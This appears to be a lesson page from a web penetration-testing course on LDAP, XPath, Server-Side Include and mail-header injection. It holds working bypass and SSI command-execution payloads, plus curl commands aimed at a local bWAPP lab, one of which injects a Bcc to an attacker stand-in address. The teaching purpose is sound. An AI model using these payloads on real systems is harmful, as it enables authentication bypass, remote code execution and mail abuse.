@@ -1,0 +1,344 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>7.10 · WSTG-INPV-05/08/07/09 · LDAP, XPath, SSI &amp; mail injection</title>
+<link rel="stylesheet" href="../../assets/course.css">
+</head>
+<body>
+<main>
+
+<nav class="topnav">
+  <a href="../../index.html">WSTG course</a>
+  <span>›</span><a href="index.html">Ch 7 · Injection</a>
+  <span>›</span><span>Lesson 7.10</span>
+  <span class="spacer"></span>
+  <a href="../../reference/interview-bank.html">Interview bank</a>
+  <a href="../../reference/wstg-map.html">WSTG map</a>
+</nav>
+
+<p class="kicker">Chapter 7 · Injection · Lesson 7.10 · WSTG-INPV-05 + 08 + 07 + 09</p>
+<h1>LDAP, XPath, SSI &amp; mail injection</h1>
+<p class="subtitle">The same bug — untrusted input reaching an interpreter — in four back ends that aren't SQL.</p>
+<div class="meta">
+  <span><b>Time</b> ~45 min</span>
+  <span><b>You'll be able to</b> detect and exploit injection into LDAP filters, XPath queries, Server-Side Includes, and IMAP/SMTP commands</span>
+  <span><b>Primary source</b> <a href="https://wstg.owasp.org/latest/11-Injection/03-LDAP_Injection/">WSTG LDAP</a> · <a href="https://wstg.owasp.org/latest/11-Injection/04-XPath_Injection/">XPath</a> · <a href="https://wstg.owasp.org/latest/11-Injection/08-SSI_Injection/">SSI</a> · <a href="https://wstg.owasp.org/latest/11-Injection/22-IMAP_SMTP_Injection/">IMAP/SMTP</a></span>
+</div>
+
+<div class="callout mission">
+  <span class="label">Why this, for you</span>
+  <p><strong>Client VAPTs:</strong> every app you test has a login and a search box, and plenty of enterprise apps back those with a directory (Active Directory via LDAP) or an XML store, not a SQL database. The classic SQLi probes miss these, so a tester who only knows SQL walks past a critical auth bypass. Webmail and "contact us" forms sit on IMAP/SMTP and leak into spam relays.
+  <strong>Interviews:</strong> "You've confirmed the login is <em>not</em> SQL — what else could it be?" is a favourite follow-up. Naming LDAP and XPath, and the <code>*)(uid=*))(|(uid=*</code> and <code>' or '1'='1</code> payloads, marks you as someone who understands injection as a <em>class</em>, not one syntax.
+  <strong>OSCP:</strong> SSI injection on an old Apache box (<code>&lt;!--#exec cmd="id"--&gt;</code>) is a straight line to remote command execution and a foothold.</p>
+</div>
+
+<div class="panel no-print" style="border-left:3px solid var(--accent);">
+  <h4>First, 60 seconds of recall (7.2 &amp; 7.4)</h4>
+  <p class="muted" style="margin-top:0;">Say the answers out loud before reading on.</p>
+  <ol style="margin:0;">
+    <li>In SQLi (7.2) a single <code>'</code> breaks the query and leaks an error. What is that one character doing to the interpreter?</li>
+    <li>In NoSQL (7.4) you bypassed a login with <code>{"$ne":null}</code> instead of a string. What made that work where a SQL payload wouldn't?</li>
+    <li>Why is the <em>detection</em> step for any injection "send a metacharacter and watch for a change", regardless of the back end?</li>
+  </ol>
+  <details><summary>Check yourself</summary>
+    <p>1. It closes the string literal the developer opened, so the rest of your input is read as query syntax, not data. 2. The login built a query from your JSON; an operator object changed the <em>structure</em> of the query, not just a value — same idea as a SQL <code>OR 1=1</code>, different language. 3. Because every injection is "data crossing into code"; the canary proves the interpreter is parsing your input, and only then does the dialect decide the payload.</p>
+  </details>
+</div>
+
+<h2><span class="num">01</span>The key idea: injection is a pattern, these are four dialects</h2>
+<p>SQL injection taught you the shape of the bug: the app builds a command by gluing your input into a string, and if it doesn't separate code from data, you steer the command. That exact pattern repeats wherever an app talks to <em>any</em> interpreter. <strong>LDAP injection</strong> (11.5) steers a directory search filter — the back end of most corporate logins. <strong>XPath injection</strong> (11.8) steers a query against an XML document, often an auth store with no access-control layer. <strong>SSI injection</strong> (11.7) smuggles Server-Side Include directives into a page the web server parses before serving — and one of those directives runs shell commands. <strong>IMAP/SMTP injection</strong> (11.9) uses CRLF to inject extra mail-protocol commands through a webmail or contact form. Four syntaxes, one habit of mind: find where your input reaches the interpreter, prove it with a metacharacter, then speak that interpreter's language.</p>
+
+<h2><span class="num">02</span>Methodology card</h2>
+<p class="muted" style="margin-top:-.3rem;">The standing structure. Walk it top to bottom on every target.</p>
+<div class="method">
+  <div class="mhead">Test non-SQL injection (LDAP / XPath / SSI / mail) — how to test, in order</div>
+  <div class="mrow first"><div class="mnum">1</div><div class="mtext"><b>Test objective</b>Identify input that reaches an LDAP filter, an XPath query, the SSI parser, or an IMAP/SMTP command, and determine whether metacharacters let you alter the interpreter's intent — bypassing auth, reading unauthorised data, running a command, or injecting mail traffic.</div></div>
+  <div class="mrow"><div class="mnum">2</div><div class="mtext"><b>Where it lives / identifiers</b>Logins and search over a directory (hint: usernames look like <code>cn=</code> / <code>uid=</code>, errors mention <em>LDAP</em> or Active Directory) point to <em>LDAP</em>. Logins over an XML store, or <code>.xml</code> data with no database, point to <em>XPath</em>. Pages served with <code>.shtml</code>, old Apache/nginx with SSI enabled, or any value reflected into a server-parsed page point to <em>SSI</em>. Webmail, "forgot password" and "contact us" forms that build a mail message point to <em>IMAP/SMTP</em>.</div></div>
+  <div class="mrow"><div class="mnum">3</div><div class="mtext"><b>First test case</b>Send one metacharacter per interpreter and watch for a change in the response. LDAP: a bare <code>*</code> or <code>(</code>. XPath: a single <code>'</code>. SSI: the characters <code>&lt;!--#</code> and see if they come back raw or get parsed. Mail: a URL-encoded CRLF (<code>%0d%0a</code>) and look for an error or a malformed message.</div></div>
+  <div class="mrow"><div class="mnum">4</div><div class="mtext"><b>If no signal → escalate</b>Move from canary to full payload. LDAP login bypass: <code>*)(uid=*))(|(uid=*</code> as the username. XPath auth bypass: <code>' or '1'='1</code> in both fields, then blind true/false inference to read the document. SSI: <code>&lt;!--#echo var="DATE_LOCAL"--&gt;</code> to prove parsing, then <code>&lt;!--#exec cmd="id"--&gt;</code> for command execution. Mail: inject an extra header or command after the CRLF (a <code>Bcc:</code> line, or an IMAP <code>CAPABILITY</code> command).</div></div>
+  <div class="mrow"><div class="mnum">5</div><div class="mtext"><b>Confirm it's real</b>Show the interpreter <em>acted</em> on the injection: you logged in without valid credentials, the search returned records you shouldn't see, the SSI directive's output (a date, a command result) appears in the page, or your injected mail header/command took effect. Capture the request and the response for the TCS report — a reflected payload that was never parsed is not a finding.</div></div>
+  <div class="mrow"><div class="mnum">6</div><div class="mtext"><b>False positives / red herrings</b>A <code>'</code> that errors because the value is used in SQL, not XPath. A <code>*</code> that is simply treated as a literal search term. SSI-looking text that is HTML-encoded on output (so it renders as literal <code>&lt;!--#…</code> and never runs). A mail form that strips or encodes CRLF server-side. And a WAF 500 that looks like an injection but is just the filter rejecting odd characters.</div></div>
+  <div class="mrow stop"><div class="mnum">7</div><div class="mtext"><b>When to stop → "not applicable"</b>You identified the interpreter behind each input, sent its metacharacters and full payloads, and every input either encodes/parameterises your data or rejects the metacharacters before they reach the interpreter — with no auth bypass, no extra data, no parsing, and no injected mail. Then record the vector as tested and sound, and move on.</div></div>
+  <div class="mrow impact"><div class="mnum">8</div><div class="mtext"><b>Business impact</b>LDAP or XPath auth bypass is a full authentication compromise of a corporate directory — critical. SSI command execution is remote code execution on the web server. Mail injection turns the app into a spam relay or lets an attacker rewrite password-reset and notification emails, a phishing and account-takeover vector the business is liable for.</div></div>
+</div>
+
+<h2><span class="num">03</span>The four dialects, side by side</h2>
+<p>Each interpreter has its own metacharacters and its own signature payload. Learn the table and you can recognise which one you're facing from the error alone.</p>
+<table>
+  <thead><tr><th>Dialect</th><th>Metacharacters</th><th>Signature payload &amp; what it does</th></tr></thead>
+  <tbody>
+    <tr><td><b>LDAP</b> (11.5)</td><td><code>&amp; | ! = ~= &gt;= &lt;= *</code> and <code>( )</code> — filters use prefix (Polish) notation</td><td><code>*)(uid=*))(|(uid=*</code> as the username rewrites the filter into one that is always true, logging you in as the first directory entry.</td></tr>
+    <tr><td><b>XPath</b> (11.8)</td><td><code>' " / [ ] ( ) =</code> and the <code>or</code> / <code>and</code> keywords</td><td><code>' or '1'='1</code> in username and password turns the node test into one that matches every user. No ACLs in XPath, so the whole document is reachable.</td></tr>
+    <tr><td><b>SSI</b> (11.7)</td><td><code>&lt; ! # = / . " - &gt;</code> — the directive delimiters</td><td><code>&lt;!--#exec cmd="id"--&gt;</code> runs a shell command when the server parses the page; <code>#include virtual=</code> reads a file.</td></tr>
+    <tr><td><b>IMAP/SMTP</b> (11.9)</td><td><code>%0d%0a</code> (CRLF), plus <code>\ ' " @ # ! |</code></td><td>A CRLF followed by <code>V100 CAPABILITY</code> (IMAP) or a <code>Bcc:</code> header (SMTP) injects an extra command/header into the mail conversation.</td></tr>
+  </tbody>
+</table>
+<p class="muted">WSTG's LDAP example filter is <code>(&amp;(cn=USER)(password=PASS))</code>; your username <code>*)(uid=*))(|(uid=*</code> closes the first clause and adds an always-true <code>(|(uid=*)</code>, so the whole AND resolves true. The XPath equivalent collapses <code>//user[name/text()='x' and pass/text()='y']</code> into a match-all with <code>' or '1'='1</code>.</p>
+
+<div class="diagram panel" style="border:1px solid var(--rule);border-radius:8px;padding:.9rem;">
+<svg viewBox="0 0 640 300" xmlns="http://www.w3.org/2000/svg" font-family="var(--sans)" font-size="12.5" role="img" aria-label="One user input flowing into four different interpreters, each with its own injection payload">
+  <text x="320" y="20" text-anchor="middle" font-weight="700" fill="var(--accent)">One input, four interpreters — same bug, four dialects</text>
+
+  <g>
+    <rect x="245" y="40" width="150" height="40" rx="6" fill="var(--accent)" opacity="0.12" stroke="var(--accent)"/>
+    <text x="320" y="58" text-anchor="middle" font-weight="700">User input</text>
+    <text x="320" y="73" text-anchor="middle" fill="var(--muted)" font-size="11">login / search / form</text>
+  </g>
+
+  <line x1="320" y1="80" x2="95" y2="120" stroke="var(--rule)"/>
+  <line x1="320" y1="80" x2="245" y2="120" stroke="var(--rule)"/>
+  <line x1="320" y1="80" x2="395" y2="120" stroke="var(--rule)"/>
+  <line x1="320" y1="80" x2="545" y2="120" stroke="var(--rule)"/>
+
+  <g>
+    <rect x="30" y="120" width="130" height="44" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="95" y="138" text-anchor="middle" font-weight="700">LDAP filter</text>
+    <text x="95" y="155" text-anchor="middle" fill="var(--muted)" font-size="10.5">directory / AD login</text>
+  </g>
+  <g>
+    <rect x="180" y="120" width="130" height="44" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="245" y="138" text-anchor="middle" font-weight="700">XPath query</text>
+    <text x="245" y="155" text-anchor="middle" fill="var(--muted)" font-size="10.5">XML store, no ACL</text>
+  </g>
+  <g>
+    <rect x="330" y="120" width="130" height="44" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="395" y="138" text-anchor="middle" font-weight="700">SSI parser</text>
+    <text x="395" y="155" text-anchor="middle" fill="var(--muted)" font-size="10.5">server-parsed page</text>
+  </g>
+  <g>
+    <rect x="480" y="120" width="130" height="44" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="545" y="138" text-anchor="middle" font-weight="700">IMAP/SMTP</text>
+    <text x="545" y="155" text-anchor="middle" fill="var(--muted)" font-size="10.5">webmail / contact</text>
+  </g>
+
+  <text x="95" y="182" text-anchor="middle" fill="var(--muted)" font-size="18">↓</text>
+  <text x="245" y="182" text-anchor="middle" fill="var(--muted)" font-size="18">↓</text>
+  <text x="395" y="182" text-anchor="middle" fill="var(--muted)" font-size="18">↓</text>
+  <text x="545" y="182" text-anchor="middle" fill="var(--muted)" font-size="18">↓</text>
+
+  <g font-size="10.5">
+    <rect x="22" y="192" width="146" height="40" rx="5" fill="none" stroke="var(--accent)" opacity="0.7"/>
+    <text x="95" y="210" text-anchor="middle" font-family="var(--mono)" font-size="10">*)(uid=*))(|(uid=*</text>
+    <text x="95" y="225" text-anchor="middle" fill="var(--muted)">auth bypass</text>
+  </g>
+  <g font-size="10.5">
+    <rect x="172" y="192" width="146" height="40" rx="5" fill="none" stroke="var(--accent)" opacity="0.7"/>
+    <text x="245" y="210" text-anchor="middle" font-family="var(--mono)" font-size="10">' or '1'='1</text>
+    <text x="245" y="225" text-anchor="middle" fill="var(--muted)">auth bypass</text>
+  </g>
+  <g font-size="10.5">
+    <rect x="322" y="192" width="146" height="40" rx="5" fill="none" stroke="var(--accent)" opacity="0.7"/>
+    <text x="395" y="210" text-anchor="middle" font-family="var(--mono)" font-size="9.5">&lt;!--#exec cmd="id"--&gt;</text>
+    <text x="395" y="225" text-anchor="middle" fill="var(--muted)">command exec</text>
+  </g>
+  <g font-size="10.5">
+    <rect x="472" y="192" width="146" height="40" rx="5" fill="none" stroke="var(--accent)" opacity="0.7"/>
+    <text x="545" y="210" text-anchor="middle" font-family="var(--mono)" font-size="10">%0d%0a Bcc: …</text>
+    <text x="545" y="225" text-anchor="middle" fill="var(--muted)">mail injection</text>
+  </g>
+
+  <rect x="30" y="252" width="580" height="38" rx="6" fill="var(--rule)" opacity="0.18" stroke="var(--rule)"/>
+  <text x="320" y="270" text-anchor="middle" font-weight="700">Detect the same way everywhere</text>
+  <text x="320" y="285" text-anchor="middle" fill="var(--muted)" font-size="11">send the interpreter's metacharacter, watch for a change — then the dialect picks the payload</text>
+</svg>
+</div>
+
+<h2><span class="num">04</span>Hands-on — probe all four against bWAPP in Docker</h2>
+<div class="callout ask"><span class="label">Where to run this (Windows + WSL)</span><p>Juice Shop has no LDAP/XPath/SSI/mail sink, so use <b>bWAPP</b>, a deliberately vulnerable PHP app that has all four. Open <code>wsl</code> and run Docker inside it (your Windows CMD has no <code>docker</code>). Then drive the requests from <code>curl.exe</code> in PowerShell or from Burp. Payloads below are shown as text, not clickable links — type them into the app's fields or request bodies yourself, in your own lab only.</p></div>
+
+<ol class="steps">
+  <li><b>Start the vulnerable lab (inside WSL)</b>
+<pre><code><span class="c"># pull and run bWAPP; it serves on port 80 of the container, mapped to localhost:8080</span>
+docker run -d --rm -p 8080:80 raesene/bwapp</code></pre>
+<p class="explain">bWAPP bundles LDAP, XPath, SSI and SMTP-header labs in one container, so you practise the whole lesson against a single target. <code>-d</code> runs it detached; <code>-p 8080:80</code> exposes it at <code>http://localhost:8080</code>. Log in as <code>bee:bug</code> and set the security level to "low" to start.</p></li>
+
+  <li><b>LDAP — send the detection canary first (beat 3)</b>
+<pre><code><span class="c"># a bare * is the LDAP wildcard; if the search widens or errors, input reaches the filter</span>
+curl.exe -s "http://localhost:8080/ldap_test.php?login=*&password=x"</code></pre>
+<p class="explain">The <code>*</code> is LDAP's "match anything". If the response changes — more results, or an LDAP error — your input is being concatenated into the filter. That single character is your proof before you reach for the full payload, exactly as a <code>'</code> is for SQL.</p></li>
+
+  <li><b>LDAP — escalate to the auth-bypass payload (beat 4)</b>
+<pre><code><span class="c"># username closes the cn clause and adds an always-true (|(uid=*)) group</span>
+curl.exe -s "http://localhost:8080/ldap_test.php?login=*)(uid=*))(|(uid=*&password=x"</code></pre>
+<p class="explain">This rewrites <code>(&amp;(cn=INPUT)(password=…))</code> into a filter that is always true, so the directory returns the first user and the app logs you in. It is the LDAP twin of <code>' OR 1=1--</code>. URL-encode the parentheses (<code>%28 %29</code>) if the browser mangles them.</p></li>
+
+  <li><b>XPath — auth bypass against the XML login</b>
+<pre><code><span class="c"># both fields carry an always-true clause; the node test matches every user</span>
+curl.exe -s "http://localhost:8080/xmli_2.php" --data "login=' or '1'='1&password=' or '1'='1"</code></pre>
+<p class="explain">The query <code>//user[login/text()='INPUT' and password/text()='INPUT']</code> collapses to a match-all. XPath has no per-node permissions, so once the test is always true you are authenticated as whoever sits first in the XML. A single <code>'</code> alone should already throw an XPath syntax error — that's your canary.</p></li>
+
+  <li><b>SSI — prove parsing, then reach command execution</b>
+<pre><code><span class="c"># first a harmless directive: if the date appears, the server parses SSI</span>
+<span class="c"># then the exec directive runs a shell command — remote code execution</span>
+curl.exe -s "http://localhost:8080/ssii.php" --data 'firstname=&lt;!--#exec cmd="id"--&gt;&lastname=x&form=submit'</code></pre>
+<p class="explain">Send <code>&lt;!--#echo var="DATE_LOCAL"--&gt;</code> first; a rendered date confirms the SSI engine is live. Then <code>&lt;!--#exec cmd="id"--&gt;</code> runs <code>id</code> on the server and prints <code>uid=…</code> into the page — that output <em>is</em> your RCE proof. If the payload comes back as literal <code>&lt;!--#…</code> text, output encoding neutralised it (a false positive for exploitation).</p></li>
+
+  <li><b>Mail — inject an extra header with CRLF</b>
+<pre><code><span class="c"># %0d%0a is CRLF; a Bcc header after it is smuggled into the outgoing message</span>
+curl.exe -s "http://localhost:8080/smtpi.php" --data "to=bee@bwapp.local%0d%0aBcc:attacker@evil.test&subject=hi&body=x&form=submit"</code></pre>
+<p class="explain">If the app builds the mail by concatenating your input into the headers without stripping CRLF, your <code>Bcc:</code> rides along and the server BCCs the attacker — the webmail/contact-form version of CRLF injection. The same CRLF trick injects raw IMAP commands (e.g. <code>%0d%0aV100 CAPABILITY</code>) in a webmail reader.</p></li>
+
+  <li><b>Apply the stop rule</b>
+<p class="explain" style="font-family:var(--sans);">You identified the interpreter behind each input, fired its metacharacter, escalated to the full payload, and confirmed the effect (login without creds, <code>uid=</code> output, a smuggled header). If an input had encoded your data or rejected the metacharacters before the interpreter, you would record "tested, not vulnerable". Here they didn't — so each becomes a finding in the TCS template with the request, the response, and the interpreter named.</p></li>
+</ol>
+
+<h2><span class="num">05</span>Practice — write the payload</h2>
+<div class="exercise panel" data-exercise>
+  <div class="task" data-model="*)(uid=*))(|(uid=*">
+    <p class="task-text"><b>1.</b> Write the classic LDAP login-bypass payload you'd put in the <em>username</em> field (the one that makes the filter always true).</p>
+    <script type="application/json" class="checks">
+      [ {"re":"\\*\\)", "ok":"Closes the clause with *)", "miss":"Start by closing the current clause: *)"},
+        {"re":"uid=\\*", "ok":"Adds an always-match uid=*", "miss":"Add an always-true term like uid=*"},
+        {"re":"\\(\\|", "ok":"Uses an OR group (|", "miss":"Add an OR group: (|"} ]
+    </script>
+    <p class="model-note">This maps <code>(&amp;(cn=INPUT)(password=…))</code> to a filter that always resolves true.</p>
+  </div>
+  <div class="task" data-model="' or '1'='1">
+    <p class="task-text"><b>2.</b> Write the XPath authentication-bypass payload for the login and password fields.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"'", "ok":"Breaks out of the string literal", "miss":"Start with a single quote to break the literal"},
+        {"re":"or", "ok":"Adds an OR condition", "miss":"Use the or keyword"},
+        {"re":"'1'\\s*=\\s*'1", "ok":"Always-true comparison", "miss":"Make it always true, e.g. '1'='1"} ]
+    </script>
+    <p class="model-note">A lone <code>'</code> is the canary; this full payload matches every node.</p>
+  </div>
+  <div class="task" data-model='&lt;!--#exec cmd="id"--&gt;'>
+    <p class="task-text"><b>3.</b> Write the SSI directive that runs the shell command <code>id</code> on the server.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"&lt;!--#|<!--#", "ok":"Opens an SSI directive", "miss":"Open with the SSI delimiter <!--#"},
+        {"re":"exec", "ok":"Uses the exec directive", "miss":"Use the exec directive"},
+        {"re":"cmd=", "ok":"Passes a command", "miss":"Pass the command with cmd="},
+        {"re":"id", "ok":"Runs id", "miss":"Run id to prove RCE"} ]
+    </script>
+    <p class="model-note">Prove parsing with <code>#echo var="DATE_LOCAL"</code> first, then escalate to <code>#exec</code>.</p>
+  </div>
+</div>
+
+<h2><span class="num">06</span>Recall check</h2>
+<div class="quiz panel" data-quiz>
+  <div class="q" data-answer="3">
+    <p class="q-text">1. Why does <code>*)(uid=*))(|(uid=*</code> bypass an LDAP login?</p>
+    <ol class="q-options">
+      <li>It overflows the username buffer and crashes the auth check</li>
+      <li>It encrypts the password clause so the server skips it</li>
+      <li>It rewrites the search filter into one that is always true</li>
+      <li>It renames the admin account to the attacker's username</li>
+    </ol>
+    <div class="q-explain">LDAP filters use prefix notation; the payload closes the <code>cn</code> clause and adds an always-match <code>(|(uid=*))</code> group, so the AND resolves true and the first directory entry is returned.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">2. What makes XPath injection especially dangerous compared with some SQL stores?</p>
+    <ol class="q-options">
+      <li>XPath has no access-control layer, so a true condition exposes the whole document</li>
+      <li>XPath queries always run with root operating-system privileges</li>
+      <li>XPath cannot be parameterised in any language</li>
+      <li>XPath automatically converts every query into a shell command</li>
+    </ol>
+    <div class="q-explain">An XML document queried by XPath has no per-node ACLs, so an always-true node test like <code>' or '1'='1</code> can read any part of the store, not just the row the developer intended.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">3. You send <code>&lt;!--#exec cmd="id"--&gt;</code> and the page shows the literal text <code>&lt;!--#exec cmd="id"--&gt;</code>. What does that mean?</p>
+    <ol class="q-options">
+      <li>Command execution succeeded and <code>id</code> returned nothing</li>
+      <li>The server is running SSI but blocked the exec directive only</li>
+      <li>The directive ran and was then deleted from the output</li>
+      <li>The input was HTML-encoded on output and never parsed — not exploitable</li>
+    </ol>
+    <div class="q-explain">Seeing the raw directive means it was treated as text, not an SSI instruction. That's a false positive for exploitation — the parser never saw it as code.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">4. Which single character is the right <em>first</em> probe for XPath injection?</p>
+    <ol class="q-options">
+      <li>A percent sign <code>%</code></li>
+      <li>A single quote <code>'</code>, to break the string literal and trigger a syntax error</li>
+      <li>A semicolon <code>;</code>, to terminate the statement</li>
+      <li>A backtick <code>`</code>, to open a subshell</li>
+    </ol>
+    <div class="q-explain">XPath string literals use quotes; a stray <code>'</code> unbalances the expression and throws an XPath error, confirming your input reaches the query before you try the full bypass.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">5. What role does <code>%0d%0a</code> play in IMAP/SMTP injection?</p>
+    <ol class="q-options">
+      <li>It base64-encodes the mail body to evade filters</li>
+      <li>It is a CRLF that ends the current line and lets you inject a new header or command</li>
+      <li>It is the SMTP command that sends the message immediately</li>
+      <li>It comments out the rest of the mail headers</li>
+    </ol>
+    <div class="q-explain">CRLF (<code>\r\n</code>) separates lines in mail protocols. Injecting it mid-value lets you start a fresh header (a <code>Bcc:</code>) or a new IMAP command, if the app doesn't strip it.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">6. <span class="muted">(from 7.2)</span> How is LDAP injection fundamentally the same bug as SQL injection?</p>
+    <ol class="q-options">
+      <li>Both only affect Microsoft products</li>
+      <li>Both require the attacker to already have admin access</li>
+      <li>Both are fixed by switching to HTTPS</li>
+      <li>Both concatenate untrusted input into an interpreter's command, mixing data with code</li>
+    </ol>
+    <div class="q-explain">Every injection in this chapter is the same root cause — unseparated data and code reaching an interpreter. Only the dialect (SQL, LDAP, XPath, SSI, mail) changes.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">7. <span class="muted">(from 7.5)</span> SSI command execution and OS command injection both end in RCE. What's the key difference in <em>where</em> the injection lands?</p>
+    <ol class="q-options">
+      <li>SSI injects a directive into a page the web server parses; command injection breaks out of a shell command the app already runs</li>
+      <li>SSI only works on Windows; command injection only on Linux</li>
+      <li>SSI needs no user input at all</li>
+      <li>There is no difference; they are the same test</li>
+    </ol>
+    <div class="q-explain">Both reach the OS, but SSI rides the server's page-parsing step (<code>#exec</code>), while classic command injection abuses a shell call the application makes with your input (<code>; id</code>). Different sink, same payoff.</div>
+  </div>
+</div>
+
+<h2><span class="num">07</span>Interview drill — the five angles</h2>
+<p class="muted" style="margin-top:-.3rem;">Say each answer out loud. The green line is what you deliver in the room.</p>
+
+<div class="ivq"><span class="ivt">A · Concept</span>
+  <p class="ivqq">What is LDAP injection, and why do corporate apps have it so often?</p>
+  <p class="ivsay">"It's SQL injection's cousin for directory services. The app builds an LDAP search filter by concatenating my input, so if I send filter metacharacters — <code>*</code>, <code>(</code>, <code>)</code>, <code>|</code> — I can rewrite the filter. Corporate apps hit it a lot because so many authenticate against Active Directory or another LDAP directory, and developers who parameterise their SQL often forget the same discipline applies to the LDAP filter."</p>
+</div>
+<div class="ivq"><span class="ivt">B · Methodology</span>
+  <p class="ivqq">A login isn't SQL. How do you test what else it could be?</p>
+  <p class="ivsay">"I profile the back end first — error text, username format, the stack. Then I probe each interpreter with its own metacharacter: a bare <code>*</code> or <code>(</code> for LDAP, a single <code>'</code> for XPath, <code>&lt;!--#</code> for SSI, a CRLF for mail. Whatever changes the response tells me the dialect. Then I escalate to the full payload — <code>*)(uid=*))(|(uid=*</code> for LDAP, <code>' or '1'='1</code> for XPath — and confirm I'm actually authenticated, not just seeing an error."</p>
+</div>
+<div class="ivq"><span class="ivt disc">C · Discriminator</span>
+  <p class="ivqq">You send an SSI payload and see the directive text in the page. Vulnerable or not?</p>
+  <p class="ivsay">"Not exploitable. If I see the literal <code>&lt;!--#exec cmd="id"--&gt;</code> reflected, the server treated it as text and HTML-encoded it on output — the SSI parser never ran it. It <em>is</em> a confirmed reflection point, which may matter for XSS, but it is a false positive for SSI command execution. I only call SSI when a harmless directive like <code>#echo var="DATE_LOCAL"</code> actually renders its value."</p>
+</div>
+<div class="ivq"><span class="ivt">D · Remediation</span>
+  <p class="ivqq">How are these fixed, and why does the fix work?</p>
+  <p class="ivsay">"Same principle as parameterised SQL: keep data out of code. For LDAP and XPath, escape or encode the filter/query metacharacters with the framework's built-in routines, or use parameterised APIs so input is only ever a value. For SSI, disable the <code>exec</code> directive and don't reflect user input into server-parsed pages; serve dynamic content through the application layer instead. For mail, strip or reject CRLF and use a mail library that sets headers through a safe API rather than string concatenation."</p>
+</div>
+<div class="ivq"><span class="ivt">E · Scenario</span>
+  <p class="ivqq">A client's "contact us" form lets you add a <code>Bcc</code> via CRLF. How bad is it, and what do you report?</p>
+  <p class="ivsay">"Bad enough to flag clearly. It makes the app an open mail relay — an attacker can BCC spam or phishing through the client's own trusted domain, which hurts deliverability and reputation, and if the same form drives password-reset or notification mail they can rewrite those messages for phishing. I'd prove it by injecting a <code>Bcc:</code> to a mailbox I control and capturing the delivered mail, then report it as CRLF/mail-header injection with the business impact: spam relay, brand abuse, and a path to account takeover via tampered reset mail."</p>
+</div>
+
+<p class="muted">These are saved in the growing <a href="../../reference/interview-bank.html#injection">interview bank</a> too.</p>
+
+<div class="callout ask">
+  <span class="label">Ask your teacher</span>
+  <p>Stand up bWAPP, run the LDAP and SSI steps, and paste what comes back — the <code>uid=</code> line from the SSI <code>#exec</code> is the money shot. We'll write it up as a finding together and decide severity for each of the four vectors.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Primary source: read this next</span>
+  <p><a href="https://wstg.owasp.org/latest/11-Injection/03-LDAP_Injection/">WSTG LDAP Injection</a>, <a href="https://wstg.owasp.org/latest/11-Injection/04-XPath_Injection/">XPath Injection</a>, <a href="https://wstg.owasp.org/latest/11-Injection/08-SSI_Injection/">SSI Injection</a> and <a href="https://wstg.owasp.org/latest/11-Injection/22-IMAP_SMTP_Injection/">IMAP/SMTP Injection</a>. ~15 minutes. Read the LDAP login-bypass filter walk-through and the IMAP command-structure (header / body / footer) section closely — those are the parts you'll reproduce on a real target.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Practice labs</span>
+  <p class="practice thm" style="margin:.25rem 0;"><span class="plabel">TryHackMe</span> <a href="https://tryhackme.com/room/ldapinjection">LDAP Injection</a> <span class="tier tier-P">Premium</span></p>
+  <p class="muted" style="margin:.4rem 0 0;">No PortSwigger Academy lab maps to LDAP/XPath/SSI/mail injection — practise those against your local bWAPP container (LDAP, XPath, SSI and SMTP labs all included).</p>
+</div>
+
+<div class="next">
+  <a href="0009-xml-injection-xxe.html">← 7.9 · XML injection &amp; XXE</a>
+  <a href="0011-parameter-pollution-mass-assignment.html">Next: 7.11 · Parameter pollution &amp; mass assignment →</a>
+</div>
+
+</main>
+<script src="../../assets/quiz.js"></script>
+<script src="../../assets/exercise.js"></script>
+</body>
+</html>
